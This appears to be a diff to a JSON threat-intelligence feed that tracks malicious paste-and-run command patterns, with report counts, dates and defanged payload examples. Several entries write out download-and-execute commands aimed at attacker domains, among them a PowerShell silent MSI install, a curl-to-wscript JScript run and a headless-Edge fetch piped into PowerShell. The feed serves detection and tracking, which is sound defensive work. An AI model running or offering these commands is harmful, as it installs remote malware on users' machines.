@@ -817,9 +817,9 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 28,
+    "ReportCount": 29,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-16T01:06:22.895000+00:00",
+    "LastSeen": "2026-12-16T02:59:23.749000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -848,7 +848,8 @@
       "cmxoci1gm16qc0omlreuhy30r",
       "cmxp1hikr17rm0omlt3z93gjd",
       "cmxp6olul18450omllxe23ryb",
-      "cmxpfjg1h007j0omlfjlahvwi"
+      "cmxpfjg1h007j0omlfjlahvwi",
+      "cmxpjks6500g70omlqqcyi7a8"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
@@ -1402,6 +1403,19 @@
     ],
     "PayloadExamples": [
       "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/nLujtXAP?d>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -"
+    ]
+  },
+  {
+    "Pattern": "cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"<URL>\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-16T02:38:38.137000+00:00",
+    "LastSeen": "2026-12-16T02:38:38.137000+00:00",
+    "ReportIds": [
+      "cmxpiu34800bt0omlh6nx31ul"
+    ],
+    "PayloadExamples": [
+      "cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"https://portaldrive7862[.]com/ue/r/p3FgARHL\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\""
     ]
   },
   {
